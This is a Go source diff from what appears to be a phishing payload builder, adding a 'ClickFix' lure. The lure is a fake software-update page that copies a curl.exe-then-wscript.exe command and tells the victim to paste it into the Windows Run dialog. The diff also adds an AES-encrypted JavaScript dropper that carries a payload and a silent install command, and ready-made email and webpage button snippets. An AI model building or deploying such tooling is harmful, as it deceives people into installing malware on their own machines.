@@ -6,10 +6,23 @@ import (
 	"encoding/base64"
 	"encoding/json"
 	"fmt"
+	"html"
 	"path/filepath"
 	"strings"
 
 	"github.com/rockss111/singnedbuilder/internal/persona"
+)
+
+// Default editable JS Dropper button label (ADR-0008). It is plaintext
+// Target-visible text and scanned by the forbidden-string gate.
+const buttonLabel = "Continue"
+
+// Operator-facing button snippet artifacts (not hosted server files).
+const (
+	buttonWebpageAFile = "button-webpage-a.html"
+	buttonEmailAFile   = "button-email-a.html"
+	buttonWebpageBFile = "button-webpage-b.html"
+	buttonEmailBFile   = "button-email-b.html"
 )
 
 // dropperEnvelope is the self-describing AES-256-CBC envelope carried in the
@@ -70,38 +83,47 @@ func stripJSONStringFieldValue(s, field string) string {
 	return s[:quoteOpen+1] + s[quoteClose:]
 }
 
-// jsDropperArtifact derives the persona-named standalone JS Dropper basename
-// from the Persona installer stem (e.g. AdobeAcrobatUpdate.hta ->
-// AdobeAcrobatUpdate.js) and builds its self-contained encrypted contents:
-// minimal plaintext launcher plus AES-256-CBC encrypted envelope carrying the
-// pinned Payload bytes, expected SHA-256, byte count, and silent install
-// command. No runtime payload fetch occurs.
-func jsDropperArtifact(pack *persona.Pack, payload *pinnedPayload) (name, body string, err error) {
+// dropperFileNames derives persona-named hosted names from the Persona
+// installer file's stem (ADR-0008): the standalone JS Dropper and the hosted
+// Continue ClickFix page. A custom .js installer keeps its hosted file, so
+// the JS Dropper takes a collision-free -dropper stem; the Continue page
+// derives from the installer stem (e.g. AdobeAcrobatUpdate.hta ->
+// AdobeAcrobatUpdate.js and AdobeAcrobatUpdateContinue.html).
+func dropperFileNames(pack *persona.Pack) (jsStem, jsName, continueName string) {
 	stem := strings.TrimSuffix(pack.InstallerFile, filepath.Ext(pack.InstallerFile))
-	jsStem := stem
-	name = jsStem + ".js"
-	if name == pack.InstallerFile { // a .js Persona installer keeps its hosted file
+	jsStem = stem
+	jsName = stem + ".js"
+	if jsName == pack.InstallerFile { // a .js Persona installer keeps its hosted file
 		jsStem = stem + "-dropper"
-		name = jsStem + ".js"
+		jsName = jsStem + ".js"
 	}
+	continueName = stem + "Continue.html"
+	return jsStem, jsName, continueName
+}
 
+// jsDropperArtifact builds the self-contained encrypted contents of the
+// standalone JS Dropper for the derived collision-free jsStem: minimal
+// plaintext launcher plus AES-256-CBC encrypted envelope carrying the pinned
+// Payload bytes, expected SHA-256, byte count, and silent install command.
+// No runtime payload fetch occurs.
+func jsDropperArtifact(jsStem string, payload *pinnedPayload) (body string, err error) {
 	key, err := randomBytes(32)
 	if err != nil {
-		return "", "", fmt.Errorf("generating JS Dropper key: %w", err)
+		return "", fmt.Errorf("generating JS Dropper key: %w", err)
 	}
 	iv, err := randomBytes(16)
 	if err != nil {
-		return "", "", fmt.Errorf("generating JS Dropper IV: %w", err)
+		return "", fmt.Errorf("generating JS Dropper IV: %w", err)
 	}
 
 	payloadCT, err := aesCBCEncrypt(key, iv, payload.data)
 	if err != nil {
-		return "", "", fmt.Errorf("encrypting JS Dropper Payload copy: %w", err)
+		return "", fmt.Errorf("encrypting JS Dropper Payload copy: %w", err)
 	}
 	installCmd := dropperInstallCommand(filepath.Base(jsStem))
 	commandCT, err := aesCBCEncrypt(key, iv, []byte(installCmd))
 	if err != nil {
-		return "", "", fmt.Errorf("encrypting JS Dropper install command: %w", err)
+		return "", fmt.Errorf("encrypting JS Dropper install command: %w", err)
 	}
 
 	env := dropperEnvelope{
@@ -115,7 +137,7 @@ func jsDropperArtifact(pack *persona.Pack, payload *pinnedPayload) (name, body s
 	}
 	meta, err := json.MarshalIndent(env, "", "  ")
 	if err != nil {
-		return "", "", fmt.Errorf("encoding JS Dropper envelope: %w", err)
+		return "", fmt.Errorf("encoding JS Dropper envelope: %w", err)
 	}
 
 	body = "// Standalone encrypted JS Dropper launcher.\n" +
@@ -124,7 +146,83 @@ func jsDropperArtifact(pack *persona.Pack, payload *pinnedPayload) (name, body s
 		"// forbidden-string scan like the pinned Payload bytes.\n" +
 		"var DROPPER_ENVELOPE = " + string(meta) + ";\n" +
 		dropperLauncher
-	return name, body, nil
+	return body, nil
+}
+
+// routeBCommand is the route-(b) ClickFix Install command: it fetches the
+// hosted standalone JS Dropper with the battery-validated curl.exe fetcher,
+// then starts it through Windows Script Host (wscript.exe, GUI subsystem, no
+// console). No unvalidated downloader rides along.
+func routeBCommand(base, jsName string) string {
+	path := "%TEMP%\\" + jsName
+	return `curl.exe -fsSL -o "` + path + `" "` + base + `/` + jsName +
+		`" && wscript.exe "` + path + `"`
+}
+
+// continuePage renders the hosted persona-named Continue ClickFix page for
+// route (b): its editable default Continue button copies routeBCommand and
+// shows the Win+R paste instructions. The button label stays plaintext
+// Target-visible text and is scanned for forbidden strings at the boundary.
+func continuePage(pack *persona.Pack, command string) string {
+	e := html.EscapeString
+	return fmt.Sprintf(`<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>%s</title>
+<style>
+  body { font-family: "Segoe UI", sans-serif; margin: 40px auto; max-width: 640px; color: #222; }
+  h1 { color: #b00; }
+  .cmd { background: #f3f3f3; border: 1px solid #ccc; padding: 10px; font-family: Consolas, monospace;
+         font-size: 13px; word-break: break-all; }
+  button { margin-top: 10px; padding: 10px 18px; background: #b00; color: #fff; border: 0;
+           border-radius: 4px; font-size: 15px; cursor: pointer; }
+</style>
+</head>
+<body>
+<h1>%s</h1>
+<p>Finish updating %s by copying one command.</p>
+<ol>
+  <li>Click the button below to copy the update command.</li>
+  <li>Press the Windows key and R together (Win+R), paste the command into the Run dialog, and press Enter.</li>
+</ol>
+<div class="cmd" id="cmd">%s</div>
+<button type="button" onclick="copyCmd()">%s</button>
+<p id="copied" hidden>Copied.</p>
+<script>
+function copyCmd() {
+  var text = document.getElementById('cmd').textContent;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(text);
+  } else {
+    var ta = document.createElement('textarea');
+    ta.value = text;
+    document.body.appendChild(ta);
+    ta.select();
+    document.execCommand('copy');
+    document.body.removeChild(ta);
+  }
+  document.getElementById('copied').hidden = false;
+}
+</script>
+</body>
+</html>
+`, e(pack.DisplayName), e(pack.DisplayName), e(pack.DisplayName), e(command), e(buttonLabel))
+}
+
+// buttonAnchorStyle keeps each snippet's anchor visually shaped like a button
+// with inline CSS: email clients strip <style> tags and scripts, so the
+// email variants stay plain anchors carrying their own styling.
+const buttonAnchorStyle = "display:inline-block;padding:10px 18px;background:#b00;color:#ffffff;" +
+	"text-decoration:none;border-radius:4px;font-family:'Segoe UI',Arial,sans-serif;font-size:15px;"
+
+// buttonSnippet renders a ready Operator-facing anchor button labeled with
+// the editable default Continue string. It is HTML for a webpage/email body,
+// never a hosted server file.
+func buttonSnippet(url, note string) string {
+	return "<!-- " + note + " -->\n" +
+		`<a href="` + html.EscapeString(url) + `" style="` + buttonAnchorStyle + `">` +
+		html.EscapeString(buttonLabel) + `</a>` + "\n"
 }
 
 func randomBytes(n int) ([]byte, error) {
